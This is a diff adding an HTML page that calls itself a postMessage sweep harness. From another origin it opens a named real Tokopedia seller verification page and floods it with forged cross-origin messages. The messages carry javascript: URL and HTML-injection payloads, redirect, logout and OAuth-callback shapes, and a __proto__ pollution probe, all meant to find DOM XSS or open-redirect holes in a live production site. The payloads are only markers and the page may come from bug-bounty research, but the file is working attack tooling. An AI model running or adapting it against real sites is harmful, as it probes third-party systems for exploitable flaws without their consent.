@@ -1,0 +1,63 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>pm27477</title>
+<h1>postMessage sweep harness for intent 27477</h1>
+<p>Opens an authenticated seller-id.tokopedia.com target in a popup and sends forged messages from this origin (tanknight.blog). No data collected.</p>
+<button id="open">OPEN TARGET</button>
+<pre id="log"></pre>
+<script>
+const TARGET = 'https://seller-id.tokopedia.com/settle/verification?shop_region=ID&z27477pm=1';
+const log = document.getElementById('log');
+let win = null, round = 0;
+function L(s){ log.textContent += s + '\n'; }
+document.getElementById('open').onclick = () => {
+  win = window.open(TARGET, 'z27477tgt');
+  L('opened ' + (win ? 'ok' : 'blocked'));
+  let n = 0;
+  const tid = setInterval(() => {
+    if (!win || win.closed) { L('done rounds=' + round); clearInterval(tid); return; }
+    const vals = [];
+    for (let i = 0; i < 12; i++) {
+      vals.push('javascript:window.__zjs27477M' + i + '=1//');
+      vals.push('<img src=x id="z27477m' + i + '">');
+    }
+    let idx = 0;
+    const v = () => vals[(idx++) % vals.length];
+    const shapes = [
+      'simulator:verify', {type:'simulator:verify', sign:v(), origin:v(), data:v()},
+      'devtool:web:ready', {type:'devtool:web:ready', url:v(), ssid:v()},
+      'redirect', {type:'redirect', url:v()}, {type:'navigate', url:v()},
+      {type:'redirect_url', redirect_url:v()}, {type:'next', next:v()},
+      {type:'callback', callback:v()}, {type:'return_url', return_url:v()},
+      {type:'url', url:v()}, {url:v(), type:'open'},
+      {event:'redirect', data:{url:v()}}, {action:'navigate', payload:v()},
+      {type:'garfishRouterPush', path:v()}, {type:'main-app-router-change', params:{pathname:v(), query:{org_id:v()}}},
+      {type:'pagePreviewUrl', pagePreviewUrl:v()}, {type:'flowTokensFormData', data:{pagePreviewUrl:v()}},
+      {type:'TTAM_INIT', data:{url:v()}}, {type:'tea:sdk:info', data:v()},
+      {type:'tea:openHeatMapCore'}, {type:'tea:openVisualABEditor'},
+      'logout', {type:'logout'}, {type:'system:logout'}, {action:'logout'},
+      {type:'switchLang', lang:v()}, {type:'switchLang', lang:'en'},
+      {type:'system:logout', redirect:v()},
+      {type:'i18nspect', data:v()}, {type:'i18nspect:open', payload:v()},
+      {type:'settle:redirect', url:v()}, {type:'settle:nav', to:v()},
+      {type:'onboard:redirect', redirect_url:v()},
+      {type:'singpass:return', state:v(), code:v()},
+      {type:'oauth:callback', code:v(), state:v()},
+      {type:'login_success', redirect_url:v()},
+      {type:'message', message:v()}, {type:'notify', content:v()},
+      {method:'push', args:[{path:v(), query:{}}]},
+      {event:'EVENT_USE_MAIN_APP_ROUTER', data:{method:'push', args:[{path:v(), query:{}}]}},
+      {type:'resize'}, {type:'scrollTo', y:0},
+      {type:'LpButton', link:{url:v()}},
+      'javascript:window.__zjs27477M99=1//',
+      '<img src=x id="z27477m99">',
+      {type:'__proto__', __proto__:{url:v()}}
+    ];
+    for (const s of shapes) {
+      try { win.postMessage(s, '*'); } catch (e) {}
+      try { win.postMessage(s, 'https://seller-id.tokopedia.com'); } catch (e) {}
+    }
+    round++; L('round ' + round + ' closed=' + win.closed);
+    if (round > 60) { clearInterval(tid); L('finished'); }
+  }, 400);
+};
+</script>
